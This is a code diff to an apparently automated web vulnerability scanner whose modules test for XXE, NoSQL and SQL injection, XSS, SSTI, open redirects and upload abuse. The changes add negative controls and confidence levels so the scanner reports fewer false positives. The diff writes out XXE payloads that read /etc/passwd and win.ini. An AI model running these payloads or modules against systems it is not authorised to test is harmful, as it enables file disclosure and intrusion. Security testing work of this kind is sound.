@@ -81,12 +81,22 @@ def _upload_candidates(ctx: AttackContext) -> list[str]:
 # ---------------------------------------------------------------------------
 
 _XXE_READS = [
-    # (payload-path, marker, platform note)
+    # (payload-path, marker, platform note) — marker MUST be file content
+    # that cannot appear unless the entity actually resolved. The old
+    # hostname variant accepted any ">token<" in the body, so an ordinary
+    # HTML page (">Google<") was reported as CRITICAL XXE. Never again:
+    # no marker, no finding.
     ("file:///etc/passwd", "root:x:0:0:", "Linux/Unix"),
-    ("file:///etc/hostname", "", "Linux hostname (any non-empty expansion)"),
     ("file:///c:/windows/win.ini", "; for 16-bit app support", "Windows"),
     ("file:///c:\\windows\\win.ini", "; for 16-bit app support", "Windows"),
 ]
+
+_XXE_BENIGN = ('<?xml version="1.0" encoding="UTF-8"?>'
+               "<stockCheck><productId>zd-benign-control</productId></stockCheck>")
+_XXE_NONEXISTENT = (
+    '<?xml version="1.0" encoding="UTF-8"?>'
+    '<!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///nonexistent-zd-control-9f3">]>'
+    "<stockCheck><productId>&xxe;</productId></stockCheck>")
 
 
 def _xxe_doc(path: str) -> str:
@@ -95,6 +105,21 @@ def _xxe_doc(path: str) -> str:
         '<!DOCTYPE r [<!ENTITY xxe SYSTEM "%s">]>'
         "<stockCheck><productId>&xxe;</productId></stockCheck>" % path
     )
+
+
+def _xxe_proven(client, url: str, field: str, doc: str, marker: str):
+    """Differential XXE proof: marker present for the entity payload and
+    absent for BOTH negative controls (entity-free benign XML and an
+    entity pointing at a nonexistent file). Returns the payload response
+    or None. A 200 / accepted upload / reflected XML proves nothing."""
+    resp = client.post(url, files={field: ("canary.xml", doc, "text/xml")})
+    if resp is None or marker not in resp.text:
+        return None
+    for control in (_XXE_BENIGN, _XXE_NONEXISTENT):
+        c = client.post(url, files={field: ("canary.xml", control, "text/xml")})
+        if c is not None and marker in c.text:
+            return None  # marker is page furniture, not file disclosure
+    return resp
 
 
 @register
@@ -113,41 +138,33 @@ class XXEUpload(AttackModule):
             for doc_path, marker, plat in _XXE_READS:
                 doc = _xxe_doc(doc_path)
                 for field in ("file", "upload"):
-                    resp = ctx.client.post(
-                        url, files={field: ("canary.xml", doc, "text/xml")})
+                    resp = _xxe_proven(ctx.client, url, field, doc, marker)
                     if resp is None:
                         continue
                     body = resp.text
-                    hit = False
-                    if marker and marker in body:
-                        hit = True
-                    elif not marker and re.search(r">[A-Za-z0-9._-]{3,}<", body):
-                        # hostname expansion: any short token reflected inside tags
-                        hit = True
-                    if hit:
-                        findings.append(Finding(
-                            title="XXE file disclosure via XML upload (confirmed)",
-                            severity="critical",
-                            category="injection",
-                            endpoint=url,
-                            description=(
-                                f"An XML upload to `{path}` resolved the external entity "
-                                f"`{doc_path}` ({plat}) and reflected the file contents. "
-                                "The XML parser expands external entities, so any local "
-                                "file readable by the service account can be exfiltrated. "
-                                "The same parser is also exposed to entity-expansion DoS "
-                                "(billion laughs / XXE DoS)."
-                            ),
-                            remediation="Disable DTD/external-entity resolution in the XML parser; prefer JSON.",
-                            evidence=Evidence(
-                                method="POST", url=url,
-                                request_body=doc,
-                                status=resp.status_code,
-                                response_headers=dict(resp.headers),
-                                response_body=body),
-                            tags=["xxe", "injection", "file-upload", "single-use"],
-                        ))
-                        return findings  # one proof is enough
+                    findings.append(Finding(confidence="confirmed",
+                        title="XXE file disclosure via XML upload (confirmed)",
+                        severity="critical",
+                        category="injection",
+                        endpoint=url,
+                        description=(
+                            f"An XML upload to `{path}` resolved the external entity "
+                            f"`{doc_path}` ({plat}) and reflected the file contents "
+                            f"(`{marker}`), while entity-free and nonexistent-file "
+                            "negative controls did not. The XML parser expands "
+                            "external entities, so any local file readable by the "
+                            "service account can be exfiltrated."
+                        ),
+                        remediation="Disable DTD/external-entity resolution in the XML parser; prefer JSON.",
+                        evidence=Evidence(
+                            method="POST", url=url,
+                            request_body=doc,
+                            status=resp.status_code,
+                            response_headers=dict(resp.headers),
+                            response_body=body),
+                        tags=["xxe", "injection", "file-upload", "single-use"],
+                    ))
+                    return findings  # one proof is enough
         return findings
 
 
@@ -200,7 +217,7 @@ class NoSQLBodyInjection(AttackModule):
                     real_fields = re.search(
                         r'"(_id|email|totalPrice|products|UserId|message|delivered|address)"\s*:', sample)
                     if real_fields and not op_echo:
-                        findings.append(Finding(
+                        findings.append(Finding(confidence="confirmed", 
                             title="NoSQL injection — operator in id path exfiltrates records (confirmed)",
                             severity="critical",
                             category="injection",
@@ -242,7 +259,7 @@ class NoSQLBodyInjection(AttackModule):
             for pid in range(1, 9):
                 r2 = ctx.client.get(f"{base}/rest/products/{pid}/reviews", headers=headers)
                 if r2 is not None and canary in r2.text:
-                    findings.append(Finding(
+                    findings.append(Finding(confidence="confirmed", 
                         title="NoSQL injection — multi-record review manipulation (confirmed)",
                         severity="critical",
                         category="injection",
@@ -326,7 +343,7 @@ class HarvestedLoginSQLi(AttackModule):
                     except Exception:
                         email_proved = False
                 if isinstance(token, str) and token.startswith("eyJ") and email_proved:
-                    findings.append(Finding(
+                    findings.append(Finding(confidence="confirmed", 
                         title=f"Login {email} via SQLi auth bypass (confirmed)",
                         severity="critical",
                         category="injection",
@@ -380,7 +397,7 @@ class HeaderXSS(AttackModule):
                 continue
             # Direct reflection into HTML — executes on render.
             if _is_html(resp) and _raw_reflected(resp.text, payload):
-                findings.append(Finding(
+                findings.append(Finding(confidence="confirmed", 
                     title="HTTP-header XSS — client-IP header reflected unescaped (confirmed)",
                     severity="high",
                     category="xss",
@@ -403,9 +420,9 @@ class HeaderXSS(AttackModule):
             # the profile/admin page executes it. Raw storage + served = the
             # same sink as a stored XSS, reached via an HTTP header.
             if not _is_html(resp) and resp.status_code == 200 and _raw_reflected(resp.text, payload):
-                findings.append(Finding(
-                    title="HTTP-header XSS — client-IP stored and served raw to rendering clients (confirmed)",
-                    severity="high",
+                findings.append(Finding(confidence="suspected", 
+                    title="HTTP-header XSS — client-IP stored and served raw (rendering unverified)",
+                    severity="medium",
                     category="xss",
                     endpoint=url,
                     description=(
@@ -427,7 +444,7 @@ class HeaderXSS(AttackModule):
         for page in ("/profile", "/administration", "/"):
             r2 = ctx.client.get(f"{base}{page}", headers=auth)
             if r2 is not None and _is_html(r2) and _raw_reflected(r2.text, payload):
-                findings.append(Finding(
+                findings.append(Finding(confidence="confirmed", 
                     title=f"HTTP-header XSS — stored client-IP rendered on {page} (confirmed)",
                     severity="high",
                     category="xss",
@@ -491,7 +508,7 @@ class ApiStoredXSS(AttackModule):
             list_url = url if re.search(r"api/", path) else f"{base}/rest/products/1/reviews"
             r2 = ctx.client.get(list_url, headers=headers)
             if r2 is not None and reformed in r2.text:
-                findings.append(Finding(
+                findings.append(Finding(confidence="confirmed", 
                     title="Server-side XSS protection bypass — nested-tag sanitizer evasion stores active payload (confirmed)",
                     severity="high",
                     category="xss",
@@ -538,9 +555,9 @@ class UploadAbuse(AttackModule):
                 url, files={"file": ("canary.html", "<html>zd-type</html>", "text/html")})
             if resp is not None and resp.status_code in (200, 201, 204) \
                     and not re.search(r"error|invalid|not allowed|unsupported", resp.text, re.I):
-                findings.append(Finding(
-                    title="Upload type bypass — active content accepted (confirmed)",
-                    severity="high",
+                findings.append(Finding(confidence="suspected", 
+                    title="Upload type bypass — active content accepted (unverified)",
+                    severity="medium",
                     category="file-access",
                     endpoint=url,
                     description=(
@@ -560,9 +577,9 @@ class UploadAbuse(AttackModule):
                 url, files={"file": ("canary.txt", big, "text/plain")})
             if resp is not None and resp.status_code in (200, 201, 204) \
                     and not re.search(r"too large|size|error|invalid", resp.text, re.I):
-                findings.append(Finding(
-                    title="Upload size limit bypass — oversized file accepted (confirmed)",
-                    severity="medium",
+                findings.append(Finding(confidence="suspected", 
+                    title="Upload size limit bypass — oversized file accepted (unverified)",
+                    severity="low",
                     category="file-access",
                     endpoint=url,
                     description=(
@@ -630,7 +647,7 @@ class RedirectAllowlistBypass(AttackModule):
                     url = f"{base}{path}?{urlencode({param: cand})}"
                     resp = _redirects_to(url, cand)
                     if resp is not None:
-                        findings.append(Finding(
+                        findings.append(Finding(confidence="confirmed", 
                             title="Open redirect — outdated allowlist entry accepted (confirmed)",
                             severity="medium",
                             category="broken-access-control",
@@ -661,7 +678,7 @@ class RedirectAllowlistBypass(AttackModule):
                     url = f"{base}{path}?{urlencode({param: smuggle})}"
                     resp = _redirects_to(url, _ARBITRARY_HOST)
                     if resp is not None:
-                        findings.append(Finding(
+                        findings.append(Finding(confidence="confirmed", 
                             title="Open redirect (allowlist bypass) — substring match smuggles arbitrary host (confirmed)",
                             severity="medium",
                             category="broken-access-control",
@@ -727,7 +744,7 @@ class JSSecretScan(AttackModule):
                 if _PLACEHOLDER_RE.search(value):
                     continue
                 redacted = value[:6] + "…" + value[-4:]
-                findings.append(Finding(
+                findings.append(Finding(confidence="confirmed", 
                     title=f"Leaked API key in client-side JavaScript — {label} (confirmed)",
                     severity="high",
                     category="information-disclosure",
@@ -809,7 +826,7 @@ class ObscureFiles(AttackModule):
                 continue  # 200 without the expected content = fallback page
             if not marker and _is_html(resp):
                 continue  # no marker to trust and it is HTML: likely the SPA shell
-            findings.append(Finding(
+            findings.append(Finding(confidence="suspected", 
                 title=f"{title} (confirmed)",
                 severity="medium",
                 category="information-disclosure",
@@ -873,7 +890,7 @@ class FeedbackForgery(AttackModule):
         if r2 is None or canary not in r2.text:
             return findings
         if re.search(rf'"UserId"\s*:\s*{foreign}', r2.text):
-            findings.append(Finding(
+            findings.append(Finding(confidence="confirmed", 
                 title="Five-star feedback accepted under a foreign UserId (confirmed)",
                 severity="high",
                 category="broken-access-control",
@@ -939,7 +956,7 @@ class AuthenticatedSSTI(AttackModule):
                     for page in ("/profile", "/"):
                         r2 = ctx.client.get(f"{base}{page}", headers=sess.auth_headers)
                         if r2 is not None and marker in r2.text and payload not in r2.text:
-                            findings.append(Finding(
+                            findings.append(Finding(confidence="confirmed", 
                                 title=f"Server-side template injection (SSTI) via {path} (confirmed)",
                                 severity="critical",
                                 category="injection",
@@ -988,7 +1005,7 @@ class ReflectedXSSHTML(AttackModule):
                 if resp is None or not _is_html(resp):
                     continue
                 if _raw_reflected(resp.text, payload):
-                    findings.append(Finding(
+                    findings.append(Finding(confidence="confirmed", 
                         title="Reflected XSS — unescaped script canary in HTML response (confirmed)",
                         severity="high",
                         category="xss",
